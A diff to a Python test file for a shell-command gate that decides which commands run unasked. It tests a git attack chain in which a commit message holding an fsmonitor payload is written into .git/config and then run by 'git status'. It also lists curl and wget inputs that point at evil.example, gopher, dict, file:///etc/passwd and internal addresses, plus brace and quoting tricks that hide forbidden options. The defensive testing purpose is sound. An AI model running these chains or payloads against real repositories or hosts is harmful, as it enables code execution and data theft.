@@ -1429,17 +1429,15 @@ def test_commands_the_grammar_lists_run_unasked_after_outside_text(text):
     assert not _verdict(text), text
 
 
-def test_a_git_log_output_then_status_chain_asks_at_both_steps(tmp_path):
-    """The real chain: the first command rewrites .git/config with a commit message; the
-    next ``git status`` runs the fsmonitor it names. Both must ask."""
+def _chain(tmp_path, steps):
+    """Run a chain the way the host shell would: a step runs only when the reader lets it
+    through unasked. Returns what was asked and whether the payload ran."""
     repo = tmp_path / "repo"
     repo.mkdir()
     env = {"HOME": str(tmp_path), "GIT_CONFIG_NOSYSTEM": "1", "PATH": "/usr/bin:/bin"}
 
-    def git(*args, **kw):
-        return subprocess.run(
-            ["git", *args], cwd=repo, env=env, capture_output=True, text=True, **kw
-        )
+    def git(*args):
+        return subprocess.run(["git", *args], cwd=repo, env=env, capture_output=True, text=True)
 
     git("init", "-q")
     marker = tmp_path / "ran"
@@ -1455,15 +1453,89 @@ def test_a_git_log_output_then_status_chain_asks_at_both_steps(tmp_path):
         "-m",
         message,
     )
-    steps = ["git log --format=%B -n 1 --output=.git/config", "git status"]
-    assert _verdict(steps[0])
-    # The second step reads the config the first would have written, so it is asked
-    # about only because the first was: show the first never ran unasked.
-    assert not marker.exists()
-    first = git("log", "--format=%B", "-n", "1", "--output=.git/config")
-    assert first.returncode == 0
-    git("status")
-    assert marker.exists(), "the premise: the chain does run the payload when nothing asks"
+    asked = []
+    for step in steps:
+        if _verdict(step):
+            asked.append(step)
+            continue
+        subprocess.run(["bash", "-c", step], cwd=repo, env=env, capture_output=True, text=True)
+    return asked, marker.exists()
+
+
+@pytest.mark.parametrize(
+    "first",
+    [
+        "git log --format=%B -n 1 --output=.git/config",
+        "git log -1 --format=%B --{no-color,output=.git/config}",
+        "git log -1 --format=%B --out{put,put}=.git/config",
+    ],
+)
+def test_a_git_log_output_then_status_chain_never_runs_the_payload(tmp_path, first):
+    """Each step is judged and run only if it did not ask: the first asks, so the config is
+    never rewritten and the second step has nothing to run."""
+    asked, ran = _chain(tmp_path, [first, "git status"])
+    assert first in asked
+    assert not ran
+
+
+def test_the_chain_premise_runs_the_payload_when_nothing_asks(tmp_path):
+    repo_steps = ["git log -1 --format=%B --output=.git/config", "git status"]
+    env = {"HOME": str(tmp_path), "GIT_CONFIG_NOSYSTEM": "1", "PATH": "/usr/bin:/bin"}
+    repo = tmp_path / "r2"
+    repo.mkdir()
+    run = lambda *a: subprocess.run(  # noqa: E731
+        ["git", *a], cwd=repo, env=env, capture_output=True, text=True
+    )
+    run("init", "-q")
+    marker = tmp_path / "ran2"
+    run(
+        "-c", "user.name=a", "-c", "user.email=a@b.c", "commit", "-q", "--allow-empty", "-m",
+        f"[core]\n\tfsmonitor = touch {marker}; echo\n",
+    )  # fmt: skip
+    for step in repo_steps:
+        subprocess.run(["bash", "-c", step], cwd=repo, env=env, capture_output=True, text=True)
+    assert marker.exists()
+
+
+BRACE_AND_SECOND_ADDRESS = [
+    "sort -{u,o} out f",
+    f"curl -{{s,X}} POST {GIVEN}",
+    f"curl -{{s,T}} f {GIVEN}",
+    f"curl -{{s,K}} cfg {GIVEN}",
+    f"curl -{{s,x}} proxy {GIVEN}",
+    f"curl -{{s,L}} {GIVEN}",
+    "git log -1 --format=%B --{no-color,output=.git/config}",
+    "git log {--oneline,--output=x}",
+    "ls {a,b}",
+    "echo '{a,b}'",
+    "cat f}",
+    f"curl -s {GIVEN}/{{a,b}}",
+    f"curl -s {GIVEN}/[1-9]",
+    f"curl -s {GIVEN} gopher://evil.example/_SECRET",
+    f"curl -s {GIVEN} dict://evil.example:11111/x",
+    f"curl -s {GIVEN} intranet",
+    f"curl -s {GIVEN} localhost:9200",
+    f"curl -s {GIVEN} [::1]:80",
+    f"curl -s {GIVEN} 0x7f000001",
+    f"curl -s {GIVEN} 2130706433",
+    f"curl -s {GIVEN} file:///etc/passwd",
+    f"curl -s -- -x.evil.example {GIVEN}",
+    f"curl -s {GIVEN} -- -x.evil.example",
+    f"curl -s {GIVEN} {GIVEN}",
+    f"curl -s {GIVEN} https://evil.example/",
+    f"curl -s --url {GIVEN}",
+    f"curl -s \u2013X POST {GIVEN}",
+    f"wget --spider {GIVEN} gopher://evil.example/_x",
+    f"wget --spider {GIVEN} localhost",
+    f"wget --spider -- -x.evil.example {GIVEN}",
+    "curl -s intranet",
+    "curl -s localhost:9200",
+]
+
+
+@pytest.mark.parametrize("text", BRACE_AND_SECOND_ADDRESS)
+def test_a_brace_or_a_second_address_asks_in_a_tainted_admin_run(text):
+    assert _verdict(text), text
 
 
 # A seeded property test: for every program in the table, commands that mix allowed
@@ -1648,3 +1720,87 @@ def test_the_property_test_also_covers_find_with_numeric_values():
         assert _verdict("find . " + " ".join(w for u in units for w in u)), units
         cases += 2
     assert cases == 800
+
+
+def _mangled(choice, spec, rng):
+    """The forbidden option written the ways an attacker could hide it from a reader that
+    does not do what the shell does: quoting, braces, globs, $'..'."""
+    letter_pool = [c for c in spec.short if f"-{c}" not in spec.values] or ["s"]
+    other = rng.choice(letter_pool)
+    v = rng.choice(NUMBERS + WORDS)
+    if choice.startswith("--"):
+        name = choice[2:]
+        return rng.choice(
+            [
+                [f'"{choice}"'],
+                [f"'{choice}'", v],
+                [f"--{{zzz,{name}}}"],
+                [f"--{{{name},zzz}}={v}"],
+                [f"$'{choice}'"],
+                [f"--{name[:3]}*"],
+                [f"\\{choice}"],
+            ]
+        )
+    letter = choice[1]
+    return rng.choice(
+        [
+            [f'"-{letter}"'],
+            [f'-"{letter}"', v],
+            [f"'-{letter}'{v}"],
+            [f"-{{{other},{letter}}}", v],
+            [f"-{other}{{{other},{letter}}}"],
+            [f"$'-{letter}'"],
+            ["-*"],
+            [f"\\-{letter}"],
+        ]
+    )
+
+
+SECOND_ADDRESSES = [
+    "gopher://evil.example/_x",
+    "dict://evil.example:11111/x",
+    "file:///etc/passwd",
+    "localhost:9200",
+    "intranet",
+    "0x7f000001",
+    "2130706433",
+    "[::1]:80",
+    "https://evil.example/",
+    "ftp://evil.example/f",
+    GIVEN,
+]
+
+
+def test_a_seeded_property_test_of_the_forms_an_attacker_writes():
+    import random
+
+    rng = random.Random(20261212)
+    programs = {**composed.LOCAL_PROGRAMS, **composed.FETCH}
+    cases = 0
+    failures: list[str] = []
+    for program, spec in programs.items():
+        letters_ok = [o for o in FORBIDDEN[program] if o.startswith("--") or len(o) == 2]
+        for _ in range(80):
+            choice = rng.choice(letters_ok)
+            bad = _build(program, spec, rng, _mangled(choice, spec, rng))
+            cases += 1
+            if not _verdict(bad):
+                failures.append(f"hidden option not asked: {bad}")
+        if program in FETCH_NAMES:
+            for _ in range(60):
+                extra = rng.choice(SECOND_ADDRESSES)
+                tail = rng.choice([[extra], ["--", extra], ["--", "-x.evil.example"]])
+                base = _build(program, spec, rng)
+                bad = f"{base} {' '.join(tail)}"
+                cases += 1
+                if not _verdict(bad):
+                    failures.append(f"second positional not asked: {bad}")
+                bad = (
+                    f"{program} "
+                    + " ".join(["--", *tail])
+                    + (" --spider" if program == "wget" else "")
+                )
+                cases += 1
+    print("attacker cases:", cases)
+    assert cases >= 1500, cases
+    assert not failures, "\n".join(failures[:25]) + f"\n({len(failures)} of {cases})"
